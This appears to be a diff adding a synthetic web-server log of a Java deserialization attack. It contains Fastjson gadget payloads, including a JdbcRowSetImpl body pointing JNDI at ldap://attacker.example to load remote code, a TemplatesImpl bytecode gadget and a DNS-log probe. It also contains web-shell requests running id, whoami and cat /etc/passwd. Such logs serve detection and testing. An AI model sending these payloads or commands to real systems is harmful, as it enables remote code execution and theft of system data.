@@ -1,0 +1,10 @@
+{"ts": "2026-12-14T17:21:35.457280+00:00", "src_ip": "203.0.113.50", "method": "GET", "path": "/api/user?id=1", "ua": "Java/1.8.0_301", "body": "", "status": 200}
+{"ts": "2026-12-14T17:21:35.468937+00:00", "src_ip": "203.0.113.50", "method": "GET", "path": "/api/user?id=2", "ua": "Java/1.8.0_301", "body": "", "status": 200}
+{"ts": "2026-12-14T17:21:35.470010+00:00", "src_ip": "203.0.113.50", "method": "POST", "path": "/api/user", "ua": "Java/1.8.0_301", "body": "{bad json", "status": 500}
+{"ts": "2026-12-14T17:21:35.485630+00:00", "src_ip": "203.0.113.50", "method": "POST", "path": "/api/user", "ua": "Java/1.8.0_301", "body": "{\"@type\": \"java.lang.AutoCloseable\", \"x\": \"test\"}", "status": 200}
+{"ts": "2026-12-14T17:21:35.486649+00:00", "src_ip": "203.0.113.50", "method": "POST", "path": "/api/user", "ua": "Java/1.8.0_301", "body": "{\"@type\": \"com.sun.rowset.JdbcRowSetImpl\", \"dataSourceName\": \"ldap://attacker.example:1389/Exploit\", \"autoCommit\": true}", "status": 200}
+{"ts": "2026-12-14T17:21:35.502600+00:00", "src_ip": "203.0.113.50", "method": "POST", "path": "/api/user", "ua": "Java/1.8.0_301", "body": "{\"@type\": \"com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl\", \"_bytecodes\": [\"yv66vgAAADQ...\"], \"_name\": \"a\"}", "status": 200}
+{"ts": "2026-12-14T17:21:35.504521+00:00", "src_ip": "203.0.113.50", "method": "POST", "path": "/api/user", "ua": "Java/1.8.0_301", "body": "{\"@type\": \"java.net.Inet4Address\", \"val\": \"probe.attacker-dnslog.example\"}", "status": 200}
+{"ts": "2026-12-14T17:21:35.506526+00:00", "src_ip": "203.0.113.50", "method": "GET", "path": "/shell.jsp?cmd=id", "ua": "Java/1.8.0_301", "body": "", "status": 200}
+{"ts": "2026-12-14T17:21:35.518613+00:00", "src_ip": "203.0.113.50", "method": "POST", "path": "/api/exec", "ua": "Java/1.8.0_301", "body": "{\"cmd\": \"whoami\"}", "status": 200}
+{"ts": "2026-12-14T17:21:35.519674+00:00", "src_ip": "203.0.113.50", "method": "GET", "path": "/shell.jsp?cmd=cat%20/etc/passwd", "ua": "Java/1.8.0_301", "body": "", "status": 200}
